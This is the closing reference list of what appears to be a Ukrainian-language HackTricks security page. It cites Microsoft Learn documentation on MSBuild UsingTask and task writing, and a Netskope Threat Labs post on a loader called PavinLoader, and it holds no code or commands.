+- [29] [Microsoft Learn — елемент UsingTask (MSBuild)](https://learn.microsoft.com/en-us/visualstudio/msbuild/usingtask-element-msbuild?view=visualstudio)
+- [30] [Microsoft Learn — написання завдань для MSBuild](https://learn.microsoft.com/en-us/visualstudio/msbuild/task-writing?view=visualstudio)
+- [31] [Netskope Threat Labs — новий ланцюжок PavinLoader зсередини](https://threatlabs.netskope.com/blog/2026/11/inside-pavinloader)
 
 {{#include ../../banners/hacktricks-training.md}}
